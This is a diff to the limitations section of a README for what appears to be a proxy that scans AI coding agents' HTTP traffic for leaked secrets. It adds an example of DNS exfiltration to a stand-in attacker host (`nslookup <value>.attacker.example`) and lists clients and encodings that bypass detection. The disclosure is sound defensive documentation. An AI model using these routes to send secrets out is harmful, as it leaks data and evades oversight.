@@ -225,13 +225,15 @@ logged.
 - **It is not enforcement.** Anything that ignores `HTTPS_PROXY` goes around it. Known on Windows: PowerShell 5.1
   `Invoke-WebRequest` ignores `HTTPS_PROXY` (it went direct in testing); `curl -q` skips the curl config;
   Node before 24, or libraries that build their own HTTP agent, may ignore the proxy variables. Clients that pin
-  certificates fail rather than leak.
+  certificates fail rather than leak. DNS lookups, git over SSH and other non-HTTP protocols never pass through
+  the proxy, so a value in a hostname (`nslookup <value>.attacker.example`) is not seen.
 - It does not scan model traffic. A secret in a prompt reaches the model provider as before.
 - `NO_PROXY` is removed for the agent, so local services the agent calls over HTTP also go through the proxy.
 - The per-session curl config replaces your own `~/.curlrc` for that session, and turns Schannel's revocation
   check to best effort (the proxy CA has no revocation endpoint).
 - Regex and exact-match detection only: encoded, split or unregistered secrets that do not look like a known
-  format are missed.
+  format are missed. Every technique tested so far, caught or not, is listed in
+  [docs/security/bypass-tests.md](docs/security/bypass-tests.md).
 - Tested so far: 84 tests in CI on Ubuntu and Windows with Python 3.12 and 3.14 against local fake servers;
   locally on Windows 11 with Python 3.14, Schannel curl 8.18 and 8.22, Node 24 and Git for Windows 2.53
   (Schannel); and Claude Code 2.1.330 end to end on Windows 11 (above). Not yet tested: Codex and other agents,
